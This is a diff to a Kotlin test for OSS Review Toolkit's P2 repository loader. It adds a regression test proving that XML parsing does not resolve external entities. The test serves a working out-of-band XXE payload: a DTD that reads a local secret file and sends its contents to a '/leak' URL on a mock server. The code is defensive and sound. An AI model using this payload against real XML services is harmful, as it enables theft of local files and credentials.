@@ -22,6 +22,7 @@ package org.ossreviewtoolkit.plugins.packagemanagers.maven.tycho
 import com.github.tomakehurst.wiremock.WireMockServer
 import com.github.tomakehurst.wiremock.client.WireMock.aResponse
 import com.github.tomakehurst.wiremock.client.WireMock.get
+import com.github.tomakehurst.wiremock.client.WireMock.getRequestedFor
 import com.github.tomakehurst.wiremock.client.WireMock.urlPathEqualTo
 import com.github.tomakehurst.wiremock.core.WireMockConfiguration
 
@@ -201,6 +202,48 @@ class P2RepositoryContentLoaderTest : WordSpec({
                     content.artifacts.keys shouldHaveSize 2
                     content.childRepositories shouldHaveSize 2
                 }
+        }
+
+        listOf("artifacts.xml", "compositeArtifacts.xml").forEach { fileName ->
+            "not resolve external entities in $fileName" {
+                val secretFile = tempdir().resolve("secret.txt").apply { writeText(SECRET) }
+                val baseUrl = "http://localhost:${server.port()}"
+
+                // Serve a document that loads a DTD which reads a local file and sends its content to the server.
+                server.stubFor(
+                    get(urlPathEqualTo("$REPOSITORY_BASE_PATH/$fileName"))
+                        .willReturn(
+                            aResponse().withStatus(200).withBody(
+                                """
+                                    <?xml version="1.0" encoding="UTF-8"?>
+                                    <!DOCTYPE repository [
+                                      <!ENTITY % dtd SYSTEM "$baseUrl$REPOSITORY_BASE_PATH/evil.dtd">
+                                      %dtd;
+                                    ]>
+                                    <repository/>
+                                """.trimIndent()
+                            )
+                        )
+                )
+                server.stubFor(
+                    get(urlPathEqualTo("$REPOSITORY_BASE_PATH/evil.dtd"))
+                        .willReturn(
+                            aResponse().withStatus(200).withBody(
+                                """
+                                    <!ENTITY % file SYSTEM "${secretFile.toURI()}">
+                                    <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM '$baseUrl/leak?d=%file;'>">
+                                    %eval;
+                                    %exfil;
+                                """.trimIndent()
+                            )
+                        )
+                )
+
+                P2RepositoryContentLoader.loadRepositoryContent(tempdir(), server.repositoryUrl()).shouldBeFailure()
+
+                server.findAll(getRequestedFor(urlPathEqualTo("/leak"))) should beEmpty()
+                server.findAll(getRequestedFor(urlPathEqualTo("$REPOSITORY_BASE_PATH/evil.dtd"))) should beEmpty()
+            }
         }
     }
 
@@ -389,6 +432,9 @@ class P2RepositoryContentLoaderTest : WordSpec({
         }
     }
 })
+
+/** The content of a local file that must not leak to a P2 repository server. */
+private const val SECRET = "SECRET-TOKEN-12345"
 
 /** The root folder for files to be downloaded from the WireMock server. */
 private const val TEST_FILES_ROOT = "src/test/assets"
